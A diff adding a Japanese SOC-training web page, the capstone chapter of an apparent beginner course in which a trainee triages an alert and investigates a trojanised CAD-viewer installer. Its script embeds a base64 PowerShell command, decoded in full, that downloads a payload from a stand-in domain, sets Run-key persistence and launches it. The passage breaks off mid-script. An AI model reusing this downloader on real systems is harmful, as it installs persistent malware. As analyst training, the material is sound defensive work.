@@ -1,0 +1,514 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>第10章 総合演習|はじめてのSOC</title>
+<meta name="description" content="夜勤に届いた1件のアラートを、SIEM・プロセスツリー・解読・通信・脅威情報・ハンティング・ATT&CK・報告まで、ひとりで最後まで調べる総合演習。">
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=M+PLUS+Rounded+1c:wght@500;800&family=Zen+Maru+Gothic:wght@500;700&family=M+PLUS+1+Code:wght@500;700&display=swap">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<div class="layout">
+<nav class="toc" id="toc" aria-label="もくじ"></nav>
+<main class="wrap">
+
+<header class="hero">
+  <span class="eyebrow">応用編 はじめてのSOC</span>
+  <h1>第10章 総合演習</h1>
+  <p class="sub">夜勤のアラートを、ひとりで最後まで調べる</p>
+  <div class="meta"><span class="chip">所要時間 約30分</span><span class="chip">ステップ 8つ</span><span class="chip">フラグ 1つ</span><span class="chip" id="clearChip" hidden>クリア済み</span></div>
+</header>
+
+<section class="scene" aria-labelledby="s0">
+  <div class="scene-head"><span class="scene-no">⓪</span><h2 id="s0">1か月後の夜</h2></div>
+  <p>年が明けて、1月13日の深夜2時47分。マモル君は、はじめての夜勤です。</p>
+  <div class="msg pt-hikari"><span class="avatar"><svg aria-hidden="true"><use href="#av-hikari"/></svg></span><p class="bubble"><span class="name">ヒカリ先輩</span>今夜、わたしは横で見ているだけ。口は出さないよ。これまで覚えた道具を使って、ひとりで最後まで調べてみて。</p></div>
+  <div class="msg pt-mamoru right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamoru"/></svg></span><p class="bubble"><span class="name">マモル君</span>は、はい！ ……あっ、さっそくアラートが鳴りました！</p></div>
+  <div class="todo">
+    <h3>この章の進め方</h3>
+    <ul>
+      <li>8つのステップを、上から順に進めます。ヒントはありません</li>
+      <li>クイズは、<b>最初に選んだ答え</b>でスコアが決まります(答え合わせが何回かあるものは、1回目)</li>
+      <li>スコアに関係なく、最後まで終えるとフラグを獲得できます</li>
+    </ul>
+  </div>
+  <p class="score-bar" id="scoreBar" aria-live="polite"></p>
+</section>
+
+<section class="scene" aria-labelledby="s1">
+  <div class="scene-head"><span class="scene-no">1</span><h2 id="s1">STEP 1 振り分ける</h2></div>
+  <div class="soc-console">
+    <div class="soc-bar"><b class="soc-brand">KAGIMARU SOC CONSOLE</b><span class="soc-target">監視先:マモリス建設 / 1月13日(水)</span></div>
+    <div class="alert-card">
+      <p class="alert-top"><span class="soc-time">02:47</span><span class="sev sev-h">高</span><b>Runキーへの、あやしい登録</b></p>
+      <dl class="soc-dl">
+        <dt>検知したルール</dt><dd>Sigma:Runキーへの、あやしい登録(第6章で追加したルール)</dd>
+        <dt>対象</dt><dd>MKS-SE-11(設計部のPC)</dd>
+        <dt>ユーザー</dt><dd>k.ono(設計部 小野さん)</dd>
+        <dt>内容</dt><dd>powershell.exe が、Run に CadSync = C:\ProgramData\CadSync\cadsync.exe を登録</dd>
+      </dl>
+      <div class="soc-ctx"><b>参考情報</b><p>情報システム課の作業予定:なし。勤怠システム:小野さんは1月12日 18:02 に退勤。PCは電源が入ったまま。</p></div>
+    </div>
+  </div>
+  <div class="q"><p class="q-text"><span class="q-no">Q1</span>このアラートを、どう振り分ける？</p><div class="opts" id="q1" role="group" aria-label="Q1の答え"></div><p class="fb" id="q1Fb" hidden></p></div>
+</section>
+
+<section class="scene" aria-labelledby="s2">
+  <div class="scene-head"><span class="scene-no">2</span><h2 id="s2">STEP 2 SIEMで探す</h2></div>
+  <p>使える書き方は、第1章と同じです(<code>field=値</code>、<code>*</code>、空白で「どちらにも」、<code>| count by フィールド</code>)。フィールド:time、source、host、user、event、file、process、parent、domain。</p>
+  <div class="lab">
+    <div class="lab-head"><h3>KAGIMARU SIEM</h3><span>1月12日〜13日の記録</span></div>
+    <ul class="pt-tasks" id="tasks2"></ul>
+    <div id="siem"></div>
+  </div>
+  <div class="q"><p class="q-text"><span class="q-no">Q2</span>攻撃者は、どうやって MKS-SE-11 に入りこんだ？</p><div class="opts" id="q2" role="group" aria-label="Q2の答え"></div><p class="fb" id="q2Fb" hidden></p></div>
+  <div class="q"><p class="q-text"><span class="q-no">Q3</span>同じサイトから、同じファイルをダウンロードした<b>ほかの</b>PCは？</p><div class="opts" id="q3" role="group" aria-label="Q3の答え"></div><p class="fb" id="q3Fb" hidden></p></div>
+</section>
+
+<section class="scene" aria-labelledby="s3">
+  <div class="scene-head"><span class="scene-no">3</span><h2 id="s3">STEP 3 プロセスの親子をたどる</h2></div>
+  <div class="tablewrap">
+    <table class="vs pt-rows">
+      <thead><tr><th scope="col">時刻</th><th scope="col">ID</th><th scope="col">内容(MKS-SE-11 の Sysmon)</th></tr></thead>
+      <tbody>
+        <tr><th scope="row">01/12 17:56:02</th><td>1</td><td>CADViewer_Free_Setup.exe (PID 3304) 親:explorer.exe (PID 2840)</td></tr>
+        <tr><th scope="row">01/12 17:56:40</th><td>11</td><td>CADViewer_Free_Setup.exe が作成:C:\Program Files\FreeCADViewer\viewer.exe</td></tr>
+        <tr><th scope="row">01/12 18:02:11</th><td>—</td><td>小野さんがログオフ(PCの電源は入ったまま)</td></tr>
+        <tr><th scope="row">01/13 02:46:03</th><td>1</td><td>powershell.exe (PID 7120) 親:CADViewer_Free_Setup.exe (PID 3304) 指定:-w hidden -enc JAB1ACAAPQAgACIAaAB0…</td></tr>
+        <tr><th scope="row">01/13 02:46:21</th><td>11</td><td>powershell.exe が作成:C:\ProgramData\CadSync\cadsync.exe</td></tr>
+        <tr><th scope="row">01/13 02:46:58</th><td>13</td><td>powershell.exe が設定:HKCU\…\CurrentVersion\Run\CadSync</td></tr>
+        <tr><th scope="row">01/13 02:46:59</th><td>1</td><td>cadsync.exe (PID 7488) 親:powershell.exe (PID 7120)</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="q"><p class="q-text"><span class="q-no">Q4</span>この記録から分かる、インストーラー(CADViewer_Free_Setup.exe)の<b>ずるいところ</b>は？</p><div class="opts" id="q4" role="group" aria-label="Q4の答え"></div><p class="fb" id="q4Fb" hidden></p></div>
+</section>
+
+<section class="scene" aria-labelledby="s4">
+  <div class="scene-head"><span class="scene-no">4</span><h2 id="s4">STEP 4 命令を解く</h2></div>
+  <p>PowerShellの <code>-enc</code> のうしろの文字の列を、元にもどしましょう。材料には、記録から写した全文が入っています。</p>
+  <div class="lab">
+    <div class="lab-head"><h3>CyberChef</h3><span>レシピは何度でも作りなおせます</span></div>
+    <div id="chef"></div>
+  </div>
+  <div class="soc-stack" id="misp" hidden>
+    <div class="q"><p class="q-text"><span class="q-no">Q5</span>解いた命令から、cadsync.exe を<b>どこから</b>持ってきたかが分かります。そのドメインを MISP で照らし合わせると、どうなる？</p><div class="opts" id="q5" role="group" aria-label="Q5の答え"></div><p class="fb" id="q5Fb" hidden></p></div>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s5">
+  <div class="scene-head"><span class="scene-no">5</span><h2 id="s5">STEP 5 通信を読む</h2></div>
+  <div class="tablewrap">
+    <table class="vs pt-rows">
+      <thead><tr><th scope="col">時刻</th><th scope="col">相手</th><th scope="col">中身の種類</th><th scope="col">送った量</th><th scope="col">受け取った量</th></tr></thead>
+      <tbody>
+        <tr><th scope="row">02:46:04</th><td>10.20.0.10:53(DNS)</td><td>dns:img-cache-cdn.net → 198.51.100.66</td><td>72 バイト</td><td>88 バイト</td></tr>
+        <tr><th scope="row">02:46:05</th><td>198.51.100.66:443</td><td>http(GET /c/cadsync.bin)</td><td>286 バイト</td><td>812,544 バイト</td></tr>
+        <tr><th scope="row">02:48:00</th><td>198.51.100.66:443</td><td>http(POST /api/v2/sync)</td><td>318 バイト</td><td>180 バイト</td></tr>
+        <tr><th scope="row">02:58:00</th><td>198.51.100.66:443</td><td>http(POST /api/v2/sync)</td><td>318 バイト</td><td>180 バイト</td></tr>
+        <tr><th scope="row">03:08:01</th><td>198.51.100.66:443</td><td>http(POST /api/v2/sync)</td><td>318 バイト</td><td>180 バイト</td></tr>
+        <tr><th scope="row">03:18:00</th><td>198.51.100.66:443</td><td>http(POST /api/v2/sync)</td><td>318 バイト</td><td>180 バイト</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="q"><p class="q-text"><span class="q-no">Q6</span>この通信の記録から言えることは？</p><div class="opts" id="q6" role="group" aria-label="Q6の答え"></div><p class="fb" id="q6Fb" hidden></p></div>
+</section>
+
+<section class="scene" aria-labelledby="s6">
+  <div class="scene-head"><span class="scene-no">6</span><h2 id="s6">STEP 6 会社じゅうを探す</h2></div>
+  <div class="lab">
+    <div class="lab-head"><h3>VELOCIRAPTOR</h3><span>第6章のYARAルール(SyncSvc_Family)で、全PCを調べる</span></div>
+    <div class="btns"><button class="btn" type="button" id="huntGo">ハント開始</button></div>
+    <p class="siem-meta" id="huntMeta" aria-live="polite"></p>
+    <div id="huntOut"></div>
+  </div>
+  <div class="q" id="q7Box" hidden><p class="q-text"><span class="q-no">Q7</span>MKS-SE-07 には、どう対応する？</p><div class="opts" id="q7" role="group" aria-label="Q7の答え"></div><p class="fb" id="q7Fb" hidden></p></div>
+</section>
+
+<section class="scene" aria-labelledby="s7">
+  <div class="scene-head"><span class="scene-no">7</span><h2 id="s7">STEP 7 地図にする</h2></div>
+  <div class="lab">
+    <div class="lab-head"><h3>今回使われた技術をすべて選ぼう</h3><span>3回まちがえると答えが出ます</span></div>
+    <fieldset class="pt-choices" id="ttp"><legend class="sr-only">今回使われた技術</legend></fieldset>
+    <div class="btns"><button class="btn" type="button" id="ttpCheck">答え合わせ</button></div>
+    <p class="res" id="ttpRes" aria-live="polite" hidden></p>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s8">
+  <div class="scene-head"><span class="scene-no">8</span><h2 id="s8">STEP 8 報告する</h2></div>
+  <p>丸山課長の緊急連絡先に、第一報を送ります。朝、課長が30秒で読めるように。</p>
+  <div class="lab">
+    <div class="lab-head"><h3>連絡文に入れる文をすべて選ぼう</h3><span>3回まちがえると答えが出ます</span></div>
+    <fieldset class="pt-choices" id="rep"><legend class="sr-only">連絡文に入れる文</legend></fieldset>
+    <div class="btns"><button class="btn" type="button" id="repCheck">答え合わせ</button></div>
+    <p class="res" id="repRes" aria-live="polite" hidden></p>
+    <div class="soc-mail" id="mail" hidden>
+      <span class="soc-mail-head">送信する連絡文(TLP:AMBER)</span>
+      <pre class="soc-mail-body" id="mailBody"></pre>
+    </div>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s9">
+  <div class="scene-head"><span class="scene-no">★</span><h2 id="s9">結果</h2></div>
+  <div class="pt-progress" id="flagNote">
+    <p class="note">次をすべて終えると、結果とフラグが表示されます。</p>
+    <ul id="progress"></ul>
+  </div>
+  <div class="soc-stack" id="final" hidden>
+    <div class="pt-goal">
+      <h3 id="rank"></h3>
+      <p id="rankText"></p>
+    </div>
+    <div class="msg pt-hikari"><span class="avatar"><svg aria-hidden="true"><use href="#av-hikari"/></svg></span><p class="bubble"><span class="name">ヒカリ先輩</span>おつかれさま。第6章で書いたルールが鳴って、第8章で共有した情報が照らし合わせに使えて、第7章のハントで広がりを確かめられた。ひとつひとつ覚えたことが、ちゃんとつながったね。あわてず、つなげて、見きわめる。もう立派なSOCの一員だよ。</p></div>
+    <div class="msg pt-mamoru right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamoru"/></svg></span><p class="bubble"><span class="name">マモル君</span>ありがとうございます！ ……でも、朝まであと4時間。次のアラート、来ないといいなあ。</p></div>
+  </div>
+  <div class="pt-flag" id="flag" hidden>
+    <span class="pt-flag-label">フラグ獲得</span>
+    <code class="pt-flag-code">SOC_GRADUATE</code>
+    <span class="note">第10章 クリア！ 獲得したフラグは、このブラウザに保存されました。</span>
+  </div>
+  <a class="start" id="next" href="index.html">第0章で、集めたフラグを確かめる</a>
+</section>
+
+<nav class="pager" id="pager" aria-label="ページ移動"></nav>
+<footer>まもリスとカギまるのセキュリティ教室</footer>
+</main>
+</div>
+<script src="../assets/site.js"></script>
+<script>
+/* ---------- SOC chapter 10: capstone. Every step reuses a tool from chapters 0–9; first answers are scored → flag (saved in this browser only) ---------- */
+(function(){
+  var FLAG_KEY = "soc-flags-v1", FLAG = "SOC_GRADUATE";
+  function $(id){ return document.getElementById(id); }
+  function el(tag, cls, text){ var e = document.createElement(tag); if (cls) e.className = cls; if (text != null) e.textContent = text; return e; }
+  function readFlags(){ try { return JSON.parse(localStorage.getItem(FLAG_KEY) || "[]"); } catch(e){ return []; } }
+  function saveFlag(){ var f = readFlags(); if (f.indexOf(FLAG) === -1){ f.push(FLAG); try { localStorage.setItem(FLAG_KEY, JSON.stringify(f)); } catch(e){} } }
+  function result(node, kind, head, text){
+    node.hidden = false; node.className = "res " + kind; node.textContent = "";
+    node.appendChild(el("b", null, head)); node.appendChild(document.createTextNode(text));
+  }
+  var reduce = window.matchMedia && matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+  /* ---- score: one point per item, judged on the first answer ---- */
+  var SCORED = ["q1", "q2", "q3", "q4", "q5", "q6", "q7", "ttp", "rep"], score = {};
+  function scoreIt(key, ok){ if (key in score) return; score[key] = ok; renderScore(); }
+  function renderScore(){
+    var n = 0, m = 0; for (var k in score){ m++; if (score[k]) n++; }
+    $("scoreBar").textContent = "いまのスコア:" + n + " / " + SCORED.length + "(答えた問題 " + m + " 問)";
+  }
+  renderScore();
+
+  var STEPS = {q1:"STEP 1 振り分け", siem:"STEP 2 SIEMの2つの検索", q2:"STEP 2 Q2", q3:"STEP 2 Q3", q4:"STEP 3 Q4", chef:"STEP 4 命令を解く", q5:"STEP 4 Q5", q6:"STEP 5 Q6", hunt:"STEP 6 ハント", q7:"STEP 6 Q7", ttp:"STEP 7 地図", rep:"STEP 8 報告"};
+  var done = {}; Object.keys(STEPS).forEach(function(k){ done[k] = false; });
+  function renderProgress(){
+    var ul = $("progress"); ul.textContent = "";
+    Object.keys(STEPS).forEach(function(k){ ul.appendChild(el("li", done[k] ? "done" : "", STEPS[k])); });
+  }
+  function showFlag(){ $("flag").hidden = false; $("clearChip").hidden = false; }
+  function finish(key){
+    if (done[key]) return;
+    done[key] = true; renderProgress();
+    for (var k in done) if (!done[k]) return;
+    $("flagNote").hidden = true;
+    var n = 0; SCORED.forEach(function(k){ if (score[k]) n++; });
+    var R = n === SCORED.length ? ["満点！ 一人前のSOCアナリスト", "すべて最初の答えで正解しました。どの道具を、どの順で使えばいいか、しっかり身についています。"]
+          : n >= 7 ? ["合格！ 頼れるSOCアナリスト", "ほとんどの問題に、最初の答えで正解しました。まちがえた問題の解説を読み返すと、さらに強くなれます。"]
+          : n >= 4 ? ["あと一歩！ 成長中のSOCアナリスト", "大事なところはつかめています。まちがえた問題に関係する章を、もう一度ふり返ってみよう。"]
+          : ["まずは復習から！ 見習いSOCアナリスト", "最後までやりとげたのは立派です。第0章から順にふり返って、もう一度この総合演習にいどんでみよう。"];
+    $("rank").textContent = "スコア " + n + " / " + SCORED.length + " ― " + R[0]; $("rankText").textContent = R[1];
+    $("final").hidden = false;
+    saveFlag(); showFlag();
+    if (window.Site) Site.markDone();
+  }
+  renderProgress();
+  if (readFlags().indexOf(FLAG) !== -1) showFlag();
+
+  function quiz(id, opts, ans, why, after){
+    var box = $(id), fb = $(id + "Fb");
+    opts.forEach(function(o, i){
+      var b = el("button", "opt", o); b.type = "button";
+      b.addEventListener("click", function(){
+        var ok = i === ans;
+        box.querySelectorAll("button").forEach(function(x, j){ x.disabled = true; if (j === ans) x.classList.add("is-ok"); });
+        if (!ok) b.classList.add("is-ng");
+        fb.hidden = false; fb.className = "fb " + (ok ? "ok" : "ng"); fb.textContent = "";
+        fb.appendChild(el("b", null, ok ? "正解！ " : "答えは「" + opts[ans] + "」。 "));
+        fb.appendChild(document.createTextNode(why));
+        scoreIt(id, ok); finish(id); if (after) after();
+      });
+      box.appendChild(b);
+    });
+  }
+
+  /* ---- STEP 1 ---- */
+  quiz("q1", ["問題なし", "記録して様子見", "すぐ報告"], 2,
+    "作業の予定はなく、本人は退勤後。そのPCで、PowerShellが自動起動に登録しています。12月の事件と同じ「居すわり」の手口です。すぐに調べて、報告に動きます(第0章・第6章)。");
+
+  /* ---- STEP 2: SIEM (same syntax as chapter 1) ---- */
+  function P(time, host, user, domain, x){ var r = {time: time, source: "proxy", host: host, user: user, event: "web_access", domain: domain}; for (var k in x) r[k] = x[k]; return r; }
+  function E(time, host, user, event, x){ var r = {time: time, source: "edr", host: host, user: user, event: event}; for (var k in x) r[k] = x[k]; return r; }
+  var CAD = "cad-viewer-free[.]com", SETUP = "CADViewer_Free_Setup.exe";
+  var LOGS = [
+    P("01/12 16:18", "MKS-SE-07", "t.hara", "search.example.com"),
+    P("01/12 16:20", "MKS-SE-07", "t.hara", CAD),
+    P("01/12 16:21", "MKS-SE-07", "t.hara", CAD, {event: "file_download", file: SETUP}),
+    P("01/12 16:40", "MKS-SE-12", "y.mori", "intranet.mamorisu.local"),
+    E("01/12 17:10", "MKS-SE-12", "y.mori", "process_start", {process: "cad.exe", parent: "explorer.exe"}),
+    P("01/12 17:52", "MKS-SE-11", "k.ono", "search.example.com"),
+    P("01/12 17:54", "MKS-SE-11", "k.ono", CAD),
+    P("01/12 17:55", "MKS-SE-11", "k.ono", CAD, {event: "file_download", file: SETUP}),
+    E("01/12 17:56", "MKS-SE-11", "k.ono", "process_start", {process: SETUP, parent: "explorer.exe"}),
+    {time: "01/12 18:02", source: "auth", host: "MKS-SE-11", user: "k.ono", event: "logoff"},
+    {time: "01/13 02:00", source: "ids", host: "MKS-FS-01", user: "svc-backup", event: "backup_start"},
+    E("01/13 02:46", "MKS-SE-11", "k.ono", "process_start", {process: "powershell.exe", parent: SETUP}),
+    P("01/13 02:46", "MKS-SE-11", "k.ono", "img-cache-cdn[.]net", {event: "file_download", file: "cadsync.bin"}),
+    E("01/13 02:46", "MKS-SE-11", "k.ono", "registry_set", {process: "powershell.exe", file: "Run\\CadSync"}),
+    P("01/13 02:48", "MKS-SE-11", "k.ono", "img-cache-cdn[.]net"),
+    P("01/13 02:58", "MKS-SE-11", "k.ono", "img-cache-cdn[.]net"),
+    P("01/13 03:08", "MKS-SE-11", "k.ono", "img-cache-cdn[.]net"),
+    P("01/13 03:18", "MKS-SE-11", "k.ono", "img-cache-cdn[.]net")
+  ];
+  var FIELDS = ["time", "source", "host", "user", "event", "file", "process", "parent", "domain"];
+  function norm(s){ return String(s).toLowerCase().replace(/\[\.\]/g, "."); }
+  function matcher(v){
+    var re = new RegExp("^" + norm(v).split("*").map(function(p){ return p.replace(/[.+?^${}()|[\]\\]/g, "\\$&"); }).join(".*") + "$");
+    return function(x){ return x != null && x !== "" && re.test(norm(x)); };
+  }
+  function search(q){
+    var parts = q.split("|"), cond = parts[0].trim(), pipe = parts.slice(1).join("|").trim(), tests = [];
+    if (parts.length > 2) return {err: "「|」は1回だけ使えます。"};
+    var toks = cond ? cond.split(/\s+/) : [];
+    for (var i = 0; i < toks.length; i++){
+      var t = toks[i], eq = t.indexOf("=");
+      if (eq <= 0){ var any = matcher("*" + t + "*"); tests.push(function(r){ for (var k in r) if (any(r[k])) return true; return false; }); continue; }
+      var f = t.slice(0, eq).toLowerCase(), v = t.slice(eq + 1);
+      if (FIELDS.indexOf(f) === -1) return {err: "「" + f + "」というフィールドはありません。使えるのは " + FIELDS.join("、") + " です。"};
+      if (!v) return {err: "「" + f + "=」のうしろに、探す値を書いてください。"};
+      (function(f, m){ tests.push(function(r){ return m(r[f]); }); })(f, matcher(v));
+    }
+    var rows = LOGS.filter(function(r){ return tests.every(function(fn){ return fn(r); }); });
+    if (!pipe) return {rows: rows};
+    var m = /^(?:stats\s+)?count\s+by\s+(\w+)$/i.exec(pipe);
+    if (!m) return {err: "「|」のうしろは「count by フィールド名」と書きます。"};
+    var by = m[1].toLowerCase();
+    if (FIELDS.indexOf(by) === -1) return {err: "「" + by + "」というフィールドはありません。"};
+    var counts = {}, order = [];
+    rows.forEach(function(r){ var k = r[by] || "(なし)"; if (!(k in counts)){ counts[k] = 0; order.push(k); } counts[k]++; });
+    return {rows: rows, by: by, counts: order.map(function(k){ return [k, counts[k]]; })};
+  }
+  function table(head, rows){
+    var wrap = el("div", "tablewrap"), t = el("table", "vs siem-table"), th = el("thead"), tr = el("tr"), tb = el("tbody");
+    head.forEach(function(h){ var c = el("th", null, h); c.scope = "col"; tr.appendChild(c); });
+    th.appendChild(tr); t.appendChild(th);
+    rows.forEach(function(r){ var row = el("tr"); r.forEach(function(v, i){ row.appendChild(el(i ? "td" : "th", null, v)); }); tb.appendChild(row); });
+    t.appendChild(tb); wrap.appendChild(t); return wrap;
+  }
+  var tasksDone = {}, tasksUl = $("tasks2");
+  [["host", "MKS-SE-11 の記録を、全部ならべる"], ["count", "cad-viewer-free[.]com と通信したPCを、host ごとに数える"]].forEach(function(d){
+    var li = el("li", null, d[1]); li.id = "t2" + d[0]; tasksUl.appendChild(li);
+  });
+  function task(k){ if (tasksDone[k]) return; tasksDone[k] = true; $("t2" + k).className = "done"; if (tasksDone.host && tasksDone.count) finish("siem"); }
+  (function(){
+    var root = $("siem"), box = el("div", "soc-console"), bar = el("div", "soc-bar");
+    bar.appendChild(el("b", "soc-brand", "KAGIMARU SIEM")); bar.appendChild(el("span", "soc-target", "記録 " + LOGS.length + " 件")); box.appendChild(bar);
+    var form = el("form", "siem-form"), lab = el("label", "sr-only", "検索する条件"); lab.htmlFor = "siemQ";
+    var input = el("input", "siem-input"); input.id = "siemQ"; input.type = "text"; input.placeholder = "検索の条件";
+    input.setAttribute("autocomplete", "off"); input.setAttribute("autocapitalize", "off"); input.setAttribute("spellcheck", "false");
+    var go = el("button", "btn", "検索"); go.type = "submit";
+    form.appendChild(lab); form.appendChild(input); form.appendChild(go); box.appendChild(form);
+    var meta = el("p", "siem-meta", "条件を入れて「検索」を押してください。"); meta.setAttribute("aria-live", "polite"); box.appendChild(meta);
+    var out = el("div", "siem-out"); box.appendChild(out); root.appendChild(box);
+    var SHOWN = ["file", "process", "parent", "domain"];
+    form.addEventListener("submit", function(ev){
+      ev.preventDefault();
+      var q = input.value.trim().replace(/\s+/g, " "), r = search(q); out.textContent = "";
+      if (r.err){ meta.className = "siem-meta is-err"; meta.textContent = r.err; return; }
+      meta.className = "siem-meta";
+      if (r.counts){
+        meta.textContent = r.rows.length + " 件の記録を、" + r.by + " ごとに数えました。";
+        if (r.counts.length) out.appendChild(table([r.by, "件数"], r.counts.map(function(c){ return [c[0], String(c[1])]; })));
+        if (r.by === "host" && r.rows.length && r.rows.every(function(x){ return norm(x.domain || "") === "cad-viewer-free.com"; }) && r.rows.length === LOGS.filter(function(x){ return x.domain === CAD; }).length) task("count");
+        return;
+      }
+      meta.textContent = r.rows.length + " 件 見つかりました。";
+      if (r.rows.length) out.appendChild(table(["時刻", "source", "host", "user", "event", "くわしく"], r.rows.map(function(x){
+        return [x.time, x.source, x.host, x.user, x.event, SHOWN.filter(function(k){ return x[k]; }).map(function(k){ return k + "=" + x[k]; }).join("  ")];
+      })));
+      var se11 = LOGS.filter(function(x){ return x.host === "MKS-SE-11"; });
+      if (r.rows.length === se11.length && se11.every(function(x){ return r.rows.indexOf(x) !== -1; })) task("host");
+    });
+  })();
+  quiz("q2", ["メールの添付ファイル", "無料ソフトに見せかけたインストーラーを、小野さん自身がダウンロードして実行した", "VPNのパスワードを盗まれた"], 1,
+    "17:55 に cad-viewer-free[.]com から CADViewer_Free_Setup.exe をダウンロードし、17:56 に実行しています。今回はメールではありません。前の事件と同じ入口だと決めつけないことが大切です。");
+  quiz("q3", ["MKS-SE-12(森さん)", "MKS-SE-07(原さん)", "ほかにはない"], 1,
+    "domain=cad-viewer-free* | count by host で、MKS-SE-07 も16:21にダウンロードしていたことが分かります。ただし、ダウンロードしたあと実行したかは、SIEMの記録からは分かりません。STEP 6 で確かめます。");
+
+  /* ---- STEP 3 ---- */
+  quiz("q4", [
+    "インストール中に、すぐPowerShellを動かした",
+    "ふつうのビューアーを入れて安心させ、裏に残って、人がいない夜中に PowerShell を動かした",
+    "小野さんのパスワードを盗んで、別のPCからログインした"
+  ], 1,
+    "17:56 に本物らしいビューアー(viewer.exe)を入れ、インストーラー自身は裏に残りました。そして、小野さんが帰った後の 2:46 に PowerShell を起動しています。人が見ていない時間をねらうのも、攻撃者のよくある手口です。");
+
+  /* ---- STEP 4: chef (same operations as chapter 4) ---- */
+  var ENC = "JAB1ACAAPQAgACIAaAB0AHQAcABzADoALwAvAGkAbQBnAC0AYwBhAGMAaABlAC0AYwBkAG4ALgBuAGUAdAAvAGMALwBjAGEAZABzAHkAbgBjAC4AYgBpAG4AIgAKACQAcAAgAD0AIAAiACQAZQBuAHYAOgBQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABDAGEAZABTAHkAbgBjACIACgBOAGUAdwAtAEkAdABlAG0AIAAtAEkAdABlAG0AVAB5AHAAZQAgAEQAaQByAGUAYwB0AG8AcgB5ACAALQBQAGEAdABoACAAJABwACAALQBGAG8AcgBjAGUAIAB8ACAATwB1AHQALQBOAHUAbABsAAoASQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgACQAdQAgAC0ATwB1AHQARgBpAGwAZQAgACIAJABwAFwAYwBhAGQAcwB5AG4AYwAuAGUAeABlACIACgBTAGUAdAAtAEkAdABlAG0AUAByAG8AcABlAHIAdAB5ACAALQBQAGEAdABoACAAIgBIAEsAQwBVADoAXABTAG8AZgB0AHcAYQByAGUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABSAHUAbgAiACAALQBOAGEAbQBlACAAIgBDAGEAZABTAHkAbgBjACIAIAAtAFYAYQBsAHUAZQAgACIAJABwAFwAYwBhAGQAcwB5AG4AYwAuAGUAeABlACIACgBTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAAIgAkAHAAXABjAGEAZABzAHkAbgBjAC4AZQB4AGUAIgA=";
+  var GOAL = [
+    '$u = "https://img-cache-cdn.net/c/cadsync.bin"',
+    '$p = "$env:ProgramData\\CadSync"',
+    'New-Item -ItemType Directory -Path $p -Force | Out-Null',
+    'Invoke-WebRequest -Uri $u -OutFile "$p\\cadsync.exe"',
+    'Set-ItemProperty -Path "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" -Name "CadSync" -Value "$p\\cadsync.exe"',
+    'Start-Process "$p\\cadsync.exe"'
+  ].join("\n");
+  (function(){
+    var enc = new TextEncoder(), dec = new TextDecoder("utf-8");
+    function b64e(b){ var s = ""; for (var i = 0; i < b.length; i++) s += String.fromCharCode(b[i]); return btoa(s); }
+    function b64d(t){
+      t = t.replace(/\s+/g, ""); if (!/^[A-Za-z0-9+/]*={0,2}$/.test(t)) throw new Error("Base64 に使わない文字がまざっています。");
+      while (t.length % 4) t += "="; var s = atob(t), o = new Uint8Array(s.length); for (var i = 0; i < s.length; i++) o[i] = s.charCodeAt(i); return o;
+    }
+    var OPS = {
+      from64: {label: "From Base64", run: function(b){ return b64d(dec.decode(b)); }},
+      to64: {label: "To Base64", run: function(b){ return enc.encode(b64e(b)); }},
+      utf16: {label: "UTF-16LE で読む", run: function(b){ return enc.encode(new TextDecoder("utf-16le").decode(b)); }},
+      rot13: {label: "ROT13", run: function(b){ return enc.encode(dec.decode(b).replace(/[A-Za-z]/g, function(c){ var base = c <= "Z" ? 65 : 97; return String.fromCharCode((c.charCodeAt(0) - base + 13) % 26 + base); })); }},
+      rev: {label: "逆順", run: function(b){ return new Uint8Array(Array.prototype.slice.call(b).reverse()); }}
+    };
+    var recipe = [], solved = false, root = $("chef");
+    var box = el("div", "soc-console chef"), bar = el("div", "soc-bar");
+    bar.appendChild(el("b", "soc-brand", "CYBERCHEF")); bar.appendChild(el("span", "soc-target", "ブラウザの中だけで計算します")); box.appendChild(bar);
+    var body = el("div", "chef-body");
+    var inL = el("label", "chef-h", "材料(Input)"); inL.htmlFor = "chefIn";
+    var input = el("textarea", "chef-in"); input.id = "chefIn"; input.rows = 3; input.value = ENC; input.spellcheck = false;
+    body.appendChild(inL); body.appendChild(input);
+    body.appendChild(el("p", "chef-h", "操作の棚(押すとレシピに入る)"));
+    var shelf = el("div", "opts chef-shelf");
+    Object.keys(OPS).forEach(function(k){ var b = el("button", "opt", OPS[k].label); b.type = "button"; b.addEventListener("click", function(){ if (recipe.length < 6){ recipe.push(k); draw(); calc(); } }); shelf.appendChild(b); });
+    body.appendChild(shelf);
+    body.appendChild(el("p", "chef-h", "レシピ(Recipe)"));
+    var list = el("ol", "chef-recipe"); body.appendChild(list);
+    body.appendChild(el("p", "chef-h", "できあがり(Output)"));
+    var out = el("pre", "chef-out"); out.setAttribute("aria-live", "polite"); body.appendChild(out);
+    var st = el("p", "chef-status"); body.appendChild(st);
+    box.appendChild(body); root.appendChild(box);
+    function draw(){
+      list.textContent = "";
+      if (!recipe.length){ list.appendChild(el("li", "chef-empty", "まだ空です。")); return; }
+      recipe.forEach(function(k, i){
+        var li = el("li", "chef-step"); li.appendChild(el("span", "chef-step-name", (i + 1) + ". " + OPS[k].label));
+        var x = el("button", "chef-del", "×"); x.type = "button"; x.setAttribute("aria-label", (i + 1) + "番目の " + OPS[k].label + " をレシピから外す");
